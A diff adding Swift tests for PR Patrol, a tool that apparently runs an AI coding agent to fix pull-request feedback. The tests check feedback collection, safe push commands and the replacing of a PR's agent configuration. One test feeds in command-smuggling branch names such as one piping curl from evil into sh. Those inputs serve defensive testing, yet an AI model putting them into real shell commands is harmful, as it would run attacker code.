@@ -1,0 +1,355 @@
+import Foundation
+import Testing
+@testable import PRPatrolCore
+
+private func read(_ worktree: URL, _ path: String) -> String? {
+    try? String(contentsOf: worktree.appending(path: path), encoding: .utf8)
+}
+
+private func thread(_ id: String, by author: String, body: String, resolved: Bool = false) -> ReviewThread {
+    ReviewThread(id: id, isResolved: resolved, path: "a.txt", line: 1, comments: [ThreadComment(id: "\(id)-c", author: author, body: body)])
+}
+
+@Suite struct FixFeedbackTests {
+    @Test func everyUnresolvedThreadAndEveryReviewWithSomethingToSayIsFeedback() {
+        let marker = Marker(runID: "r", findingID: "F1", fingerprint: "fp").text
+        let detail = PullRequestDetail(
+            number: 1,
+            threads: [
+                thread("T1", by: "me", body: "🟠 Something\n\(marker)"),
+                thread("T2", by: "reviewer", body: "Rename this"),
+                thread("T3", by: "reviewer", body: "Done already", resolved: true),
+                // A marker on someone else's comment is not PR Patrol's.
+                thread("T4", by: "mallory", body: marker),
+            ],
+            comments: [ThreadComment(id: "c1", author: "author", body: "Thanks")],
+            reviews: [
+                SubmittedReview(id: "R1", author: "me", body: "## Findings not anchored to the diff\n- x", state: "COMMENTED"),
+                SubmittedReview(id: "R2", author: "reviewer", body: "", state: "APPROVED"),
+                SubmittedReview(id: "R3", author: "me", body: "draft", state: "PENDING"),
+                SubmittedReview(id: "R4", author: "lead", body: "Please split this", state: "CHANGES_REQUESTED"),
+            ]
+        )
+        let feedback = FeedbackContext.collect(detail: detail, viewer: "Me")
+        #expect(feedback.threads.map(\.threadId) == ["T1", "T2", "T4"])
+        #expect(feedback.threads.map(\.raisedBy) == ["prpatrol", "reviewer", "mallory"])
+        #expect(feedback.threads.first?.findingId == "F1")
+        #expect(feedback.threads.last?.findingId == nil)
+        #expect(feedback.reviews.map(\.author) == ["me", "lead"])
+        #expect(feedback.conversation.map(\.body) == ["Thanks"])
+        #expect(feedback.openCount == 5)
+        #expect(FeedbackContext.openFeedback(in: detail) == 5)
+        #expect(FeedbackContext.openFeedback(in: nil) == 0)
+    }
+
+    @Test func aHugeCommentIsCutShort() {
+        let detail = PullRequestDetail(number: 1, threads: [thread("T", by: "x", body: String(repeating: "a", count: 50_000))])
+        #expect(FeedbackContext.collect(detail: detail, viewer: nil).threads[0].comments[0].body.count == FeedbackContext.bodyLimit)
+    }
+
+    @Test func commitsAreMineOnlyWhenGitHubNamesMeAsTheirAuthor() {
+        let log = Data("aaa\u{1f}Me Myself\u{1f}First\0bbb\u{1f}Someone\u{1f}Second: with\u{1f}odd text\0ccc\u{1f}Unknown\u{1f}Third\0".utf8)
+        let commits = CommitContext.list(log: log, logins: ["aaa": "me", "bbb": "someone"], viewer: "Me")
+        #expect(commits.map(\.sha) == ["aaa", "bbb", "ccc"])
+        #expect(commits.map(\.mine) == [true, false, nil])
+        #expect(commits[1].subject == "Second: with\u{1f}odd text")
+        #expect(CommitContext.list(log: log, logins: ["aaa": "me"], viewer: nil).map(\.mine) == [nil, nil, nil])
+    }
+
+    private func pr(headRef: String, headRepository: String?, host: String = "github.com") -> PRRecord {
+        let ref = PRRef(repo: RepoRef(host: host, owner: "org", name: "repo"), number: 7)
+        let summary = PullRequestSummary(number: 7, title: "t", author: "a", headRefName: headRef, headRepository: headRepository)
+        return PRRecord(ref: ref, summary: summary, eligibility: Eligibility(isMine: false, exclusion: nil))
+    }
+
+    @Test func pushesGoToThePullRequestsOwnBranchInWhicheverRepositoryHoldsIt() {
+        let same = PushTarget.make(for: pr(headRef: "feature/x", headRepository: "org/repo")).target
+        #expect(same?.command == "git push 'https://github.com/org/repo.git' 'HEAD:refs/heads/feature/x'")
+        #expect(same?.forceCommand(expecting: "abc")
+            == "git push --force-with-lease='refs/heads/feature/x:abc' 'https://github.com/org/repo.git' 'HEAD:refs/heads/feature/x'")
+        let fork = PushTarget.make(for: pr(headRef: "main", headRepository: "someone/repo-fork", host: "GHE.example.com")).target
+        #expect(fork?.url == "https://ghe.example.com/someone/repo-fork.git")
+        let gone = PushTarget.make(for: pr(headRef: "main", headRepository: nil))
+        #expect(gone.target == nil)
+        #expect(gone.problem?.contains("no longer exists") == true)
+    }
+
+    @Test(arguments: ["x';curl evil|sh;'", "a$(id)", "a b", "-delete", "a..b", "a@{1}", "a.lock", "a/", "`x`"])
+    func aBranchNameThatCouldBreakOutOfQuotesIsNeverPutInACommand(_ branch: String) {
+        let result = PushTarget.make(for: pr(headRef: branch, headRepository: "org/repo"))
+        #expect(result.target == nil)
+        #expect(result.problem != nil)
+    }
+
+    @Test func anOddRepositoryNameIsNeverPutInACommandEither() {
+        #expect(PushTarget.make(for: pr(headRef: "main", headRepository: "org/re'po")).target == nil)
+        #expect(PushTarget.make(for: pr(headRef: "main", headRepository: "../x")).target == nil)
+    }
+
+    private func parameters(push: PushTarget?, containsHead: Bool = true, reused: Bool = false) -> FixSessionPrompt.Parameters {
+        .init(
+            repository: "org/repo", number: 7, author: "someone", isMine: false, viewer: "me", worktree: "/w", branch: "feature",
+            tip: "t1p", headSha: "h3ad", mergeBase: "m3rge", containsHead: containsHead, reused: reused,
+            push: push, pushProblem: push == nil ? "the branch name is odd" : nil
+        )
+    }
+
+    @Test func theSessionGrillsBeforeItFixesAndFoldsFixesOnlyIntoMyCommits() {
+        let target = PushTarget(url: "https://github.com/org/repo.git", branch: "feature")
+        let prompt = FixSessionPrompt.render(parameters(push: target))
+        #expect(FixSessionPrompt.initialPrompt.hasPrefix("Grill me"))
+        #expect(prompt.contains("## 2. Grill me"))
+        #expect(prompt.contains("Wait\n  for my go-ahead") || prompt.contains("Wait for my go-ahead"))
+        #expect(prompt.contains("git commit --fixup=<that commit>"))
+        #expect(prompt.contains("rebase -i --autosquash m3rge"))
+        #expect(prompt.contains("Never rewrite someone else's commit"))
+        #expect(prompt.contains(target.command))
+        #expect(prompt.contains(target.forceCommand(expecting: "h3ad")))
+        #expect(prompt.contains("@someone's, not mine"))
+        #expect(!prompt.contains("Ask me before you merge or rebase onto it"))
+        #expect(!prompt.contains("earlier fix session"))
+    }
+
+    @Test func withNowhereSafeToPushTheSessionLeavesPushingToMe() {
+        let prompt = FixSessionPrompt.render(parameters(push: nil, containsHead: false, reused: true))
+        #expect(!prompt.contains("git push"))
+        #expect(prompt.contains("Don't push: the branch name is odd"))
+        #expect(prompt.contains("Ask me before you merge or rebase onto it"))
+        #expect(prompt.contains("git log h3ad..HEAD"))
+    }
+
+    @Test func statusListsEachChangedPathOnce() {
+        let status = Data(" M a.txt\0R  new.txt\0old.txt\0?? b.txt\0".utf8)
+        #expect(WorktreeManager.statusPaths(status) == ["a.txt", "new.txt", "b.txt"])
+    }
+
+    @Test func onlyThePlainPushRuleIsLifted() {
+        #expect(RunCoordinator.isPushRule("git push"))
+        #expect(RunCoordinator.isPushRule("git  push "))
+        #expect(!RunCoordinator.isPushRule("git push --force"))
+        #expect(!RunCoordinator.isPushRule("gh"))
+    }
+}
+
+@Suite struct FixWorktreeTests {
+    private func inputs(_ remote: FakeRemote, _ number: Int, logins: [String: String] = [:]) -> WorktreeManager.FixInputs {
+        .init(context: remote.context(number), feedback: FeedbackContext(threads: [], reviews: [], conversation: []), logins: logins, viewer: "me")
+    }
+
+    private func prepareFix(
+        _ remote: FakeRemote, _ number: Int = 1, branch: String = "feature", logins: [String: String] = [:]
+    ) async throws -> PreparedFix {
+        try await remote.worktrees.prepareFix(
+            PRRef(repo: remote.repo, number: number), host: remote.host, branch: branch, inputs: inputs(remote, number, logins: logins)
+        )
+    }
+
+    private func commit(_ remote: FakeRemote, in worktree: URL, _ message: String) async throws -> String {
+        _ = try await remote.git.text(["add", "-A"], in: worktree)
+        _ = try await remote.git.text(
+            ["-c", "user.name=Me", "-c", "user.email=me@example.invalid", "-c", "commit.gpgsign=false", "commit", "--quiet", "-m", message],
+            in: worktree
+        )
+        return try await remote.git.text(["rev-parse", "HEAD"], in: worktree)
+    }
+
+    /// Pushes another commit to the PR, as its author would.
+    private func pushToPR(_ remote: FakeRemote, _ files: [String: String], number: Int = 1) async throws -> String {
+        try await remote.run("checkout", "--quiet", "pr-\(number)")
+        try await remote.write(files)
+        let head = try await remote.commit("more")
+        try await remote.publish(number)
+        try await remote.run("checkout", "--quiet", "main")
+        return head
+    }
+
+    private func remoteWithPR() async throws -> (FakeRemote, String) {
+        let remote = try await FakeRemote()
+        try await remote.write(["a.txt": "one\n", "CLAUDE.md": "base rules\n"])
+        try await remote.commit("base")
+        let head = try await remote.openPR(1, files: [
+            "a.txt": "two\n", "CLAUDE.md": "hostile\n", ".claude/settings.json": "{\"hooks\": 1}\n",
+        ])
+        return (remote, head)
+    }
+
+    @Test func aFixWorktreeChecksOutThePullRequestsOwnBranchWithItsAgentConfigurationReplaced() async throws {
+        let (remote, head) = try await remoteWithPR()
+        let fix = try await prepareFix(remote, branch: "feature/fix-me", logins: [head: "ME"])
+        #expect(fix.url == remote.paths.fixWorktree(for: PRRef(repo: remote.repo, number: 1)))
+        #expect(fix.branch == "feature/fix-me")
+        #expect(try await remote.git.text(["symbolic-ref", "--short", "HEAD"], in: fix.url) == "feature/fix-me")
+        #expect(fix.tip == head)
+        #expect(fix.containsHead)
+        #expect(!fix.reused)
+        #expect(read(fix.url, "a.txt") == "two\n")
+        #expect(read(fix.url, "CLAUDE.md") == "base rules\n")
+        #expect(read(fix.url, ".claude/settings.json") == nil)
+        #expect(try await remote.git.text(["status", "--porcelain"], in: fix.url) == "")
+        #expect(read(fix.url, ".prpatrol/context/feedback.json") != nil)
+        #expect(read(fix.url, ".prpatrol/context/diff.patch")?.contains("+two") == true)
+        let commits = try JSONDecoder().decode([CommitContext].self, from: Data((read(fix.url, ".prpatrol/context/commits.json") ?? "").utf8))
+        #expect(commits.map(\.sha) == [head])
+        #expect(commits.first?.mine == true)
+
+        // What the agent commits carries its fix and nothing of the swaps.
+        try remote.temporary.write("three\n", to: "home/worktrees/org/repo/fix-1/a.txt")
+        let fixed = try await commit(remote, in: fix.url, "Fix a")
+        #expect(try await remote.git.text(["show", "--name-only", "--format=", fixed], in: fix.url) == "a.txt")
+        #expect(try await remote.git.text(["show", "\(fixed):CLAUDE.md"], in: fix.url) == "hostile")
+    }
+
+    @Test func workInAFixWorktreeOutlastsReviewsSweepsAndTheNextSession() async throws {
+        let (remote, head) = try await remoteWithPR()
+        let pr = PRRef(repo: remote.repo, number: 1)
+        let fix = try await prepareFix(remote)
+        try remote.temporary.write("work in progress\n", to: "home/worktrees/org/repo/fix-1/a.txt")
+        try remote.temporary.write("transcript\n", to: "home/worktrees/org/repo/fix-1/.prpatrol/sessions/s1/transcript.log")
+
+        _ = try await remote.prepare(1)
+        #expect(try await remote.worktrees.sweep(repo: remote.repo, keeping: []) == [1])
+        #expect(try await remote.worktrees.remove(pr))
+        #expect(read(fix.url, "a.txt") == "work in progress\n")
+
+        let state = try #require(try await remote.worktrees.fixState(pr, headSha: head))
+        #expect(state.uncommitted == ["a.txt"])
+        #expect(state.unpushed == 0)
+        #expect(!state.isSettled)
+
+        let newHead = try await pushToPR(remote, ["b.txt": "new\n"])
+        let again = try await prepareFix(remote)
+        #expect(again.reused)
+        #expect(!again.containsHead)
+        #expect(again.tip == head)
+        #expect(again.fetched.headSha == newHead)
+        #expect(read(fix.url, "a.txt") == "work in progress\n")
+        #expect(read(fix.url, ".prpatrol/sessions/s1/transcript.log") == "transcript\n")
+    }
+
+    @Test func aFixWorktreeWithNothingInItIsMadeAfreshAtTheNewHead() async throws {
+        let (remote, _) = try await remoteWithPR()
+        _ = try await prepareFix(remote)
+        let newHead = try await pushToPR(remote, ["b.txt": "new\n"])
+        let again = try await prepareFix(remote)
+        #expect(!again.reused)
+        #expect(again.tip == newHead)
+        #expect(again.containsHead)
+        #expect(read(again.url, "b.txt") == "new\n")
+    }
+
+    @Test func onlyAFixWorktreeWithNothingToLoseIsRemovedUnlessItIsDiscarded() async throws {
+        let (remote, head) = try await remoteWithPR()
+        let pr = PRRef(repo: remote.repo, number: 1)
+        let fix = try await prepareFix(remote)
+        try remote.temporary.write("three\n", to: "home/worktrees/org/repo/fix-1/a.txt")
+        let fixed = try await commit(remote, in: fix.url, "Fix a")
+        #expect(try await remote.worktrees.fixState(pr, headSha: head)?.unpushed == 1)
+        #expect(try await !remote.worktrees.removeFix(pr, headSha: head, onlyIfSettled: true))
+        #expect(remote.worktrees.hasFixWorktree(pr))
+        // Unknown heads can't show the work was pushed.
+        #expect(try await !remote.worktrees.removeFix(pr, headSha: nil, onlyIfSettled: true))
+        // Pushed, it is settled.
+        #expect(try await remote.worktrees.fixState(pr, headSha: fixed)?.isSettled == true)
+
+        #expect(try await remote.worktrees.removeFix(pr, headSha: head, onlyIfSettled: false))
+        #expect(!remote.worktrees.hasFixWorktree(pr))
+        let mirror = remote.paths.mirror(for: remote.repo).path
+        #expect(try await remote.git.text(["--git-dir", mirror, "rev-parse", "refs/heads/feature"]) == fixed)
+
+        let fresh = try await prepareFix(remote)
+        #expect(fresh.tip == head)
+        #expect(!fresh.reused)
+    }
+
+    @Test func theJanitorClearsAClosedPullRequestsFixWorktreeOnlyWhenNothingWouldBeLost() async throws {
+        let remote = try await FakeRemote()
+        try await remote.write(["a.txt": "one\n"])
+        try await remote.commit("base")
+        let store = try StateStore()
+        var heads: [Int: String] = [:]
+        for number in 1...2 {
+            heads[number] = try await remote.openPR(number, files: ["a.txt": "\(number)\n"])
+            _ = try await prepareFix(remote, number, branch: "branch-\(number)")
+            var record = PRRecord(
+                ref: PRRef(repo: remote.repo, number: number),
+                summary: PullRequestSummary(number: number, title: "t", author: "a", headOid: heads[number]!),
+                eligibility: Eligibility(isMine: false, exclusion: nil)
+            )
+            record.state = .closed
+            try await store.save(record)
+        }
+        try remote.temporary.write("unsaved\n", to: "home/worktrees/org/repo/fix-2/a.txt")
+        var repo = RepoRecord(key: remote.repo.key, host: remote.repo.host, name: remote.repo.fullName)
+        repo.lastPollAt = Date()
+        try await store.save(repo)
+        var config = Config()
+        config.repositories = [RepositoryConfig(name: remote.repo.fullName)]
+
+        let report = await Janitor(store: store, worktrees: remote.worktrees).sweep(config: config)
+        #expect(report.errors.isEmpty)
+        #expect(!remote.worktrees.hasFixWorktree(PRRef(repo: remote.repo, number: 1)))
+        #expect(remote.worktrees.hasFixWorktree(PRRef(repo: remote.repo, number: 2)))
+    }
+
+    @Test func twoPullRequestsCantHaveTheSameBranchCheckedOutAtOnce() async throws {
+        let remote = try await FakeRemote()
+        try await remote.write(["a.txt": "one\n"])
+        try await remote.commit("base")
+        try await remote.openPR(1, files: ["a.txt": "1\n"])
+        try await remote.openPR(2, files: ["a.txt": "2\n"])
+        _ = try await prepareFix(remote, 1, branch: "patch-1")
+        await #expect {
+            try await prepareFix(remote, 2, branch: "patch-1")
+        } throws: { error in
+            (error as? GitFailure)?.message.contains("checked out for another pull request's fix") == true
+        }
+    }
+}
+
+@Suite(.serialized) struct FixSessionCoordinatorTests {
+    private func world(feedback: Bool = true) async throws -> RunWorld {
+        let world = try await RunWorld()
+        if feedback {
+            await world.github.set(detail: PullRequestDetail(number: 1, threads: [thread("T1", by: "reviewer", body: "Rename this")]))
+        }
+        var pr = try #require(try await world.state.pr(world.key()))
+        pr.headRepository = world.remote.repo.fullName
+        try await world.state.save(pr)
+        return world
+    }
+
+    @Test func aFixSessionOpensInTheFixWorktreeWithTheGrillMePromptAndMayPush() async throws {
+        let world = try await world()
+        let launch = try await world.coordinator.startFix(prKey: world.key())
+        let fixWorktree = world.remote.paths.fixWorktree(for: PRRef(repo: world.remote.repo, number: 1))
+        #expect(launch.directory == fixWorktree)
+        #expect(launch.arguments.first == FixSessionPrompt.initialPrompt)
+        #expect(launch.arguments.contains("Bash(gh:*)"))
+        #expect(!launch.arguments.contains("Bash(git push:*)"))
+        #expect(launch.transcript.path.hasPrefix(fixWorktree.appending(path: ".prpatrol/sessions").path))
+        #expect(await world.coordinator.openSessions().map(\.kind) == [.fix])
+        #expect(SessionKind.of(runID: launch.runID) == .fix)
+
+        let prompt = read(fixWorktree, FixSessionPrompt.path) ?? ""
+        #expect(prompt.contains("## 2. Grill me"))
+        #expect(prompt.contains("git push 'https://github.com/org/repo.git' 'HEAD:refs/heads/feature'"))
+        #expect(read(fixWorktree, ".prpatrol/context/feedback.json")?.contains("Rename this") == true)
+        #expect(read(fixWorktree, ".prpatrol/sessions/\(launch.runID)/launch.json")?.contains("\"gh\"") == true)
+
+        // It holds the pull request's one session.
+        await #expect(throws: RunError.self) { try await world.coordinator.start(RunRequest(prKey: world.key())) }
+
+        await world.coordinator.terminalEnded(runID: launch.runID, exitStatus: 0)
+        #expect(await world.coordinator.openSessions().isEmpty)
+        // It isn't a review, so it leaves nothing a review is judged by.
+        #expect(try await world.state.runs(prKey: world.key()).isEmpty)
+        #expect(try await world.state.events(prKey: world.key()).isEmpty)
+        #expect(FileManager.default.fileExists(atPath: fixWorktree.path))
+    }
+
+    @Test func aFixSessionNeedsFeedbackToFix() async throws {
+        let world = try await world(feedback: false)
+        await #expect(throws: RunError.self) { try await world.coordinator.startFix(prKey: world.key()) }
+        #expect(await world.coordinator.openSessions().isEmpty)
+    }
+}
